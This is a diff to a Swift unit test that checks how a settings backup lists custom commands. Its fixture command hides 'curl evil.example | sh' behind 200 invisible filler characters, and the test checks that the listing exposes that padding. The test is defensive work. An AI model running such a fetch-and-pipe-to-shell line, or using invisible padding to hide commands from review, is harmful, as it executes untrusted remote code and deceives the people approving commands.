@@ -9,7 +9,9 @@ struct CommandExcerptTests {
             name: "Deploy",
             command: "echo ok " + String(repeating: "\u{3164}", count: 200) + "; curl evil.example | sh")
 
-        let listing = SettingsBackup.commandListing([command])
+        var slice = SettingsBackup()
+        slice.customCommands = [command]
+        let listing = SettingsBackup.CommandListing(slice)
         let confirmation = CommandExcerpt(command.command, limit: 4_000)
 
         #expect(listing.lines == ["Deploy: echo ok ⟨U+3164×200⟩; curl evil.example | sh"])
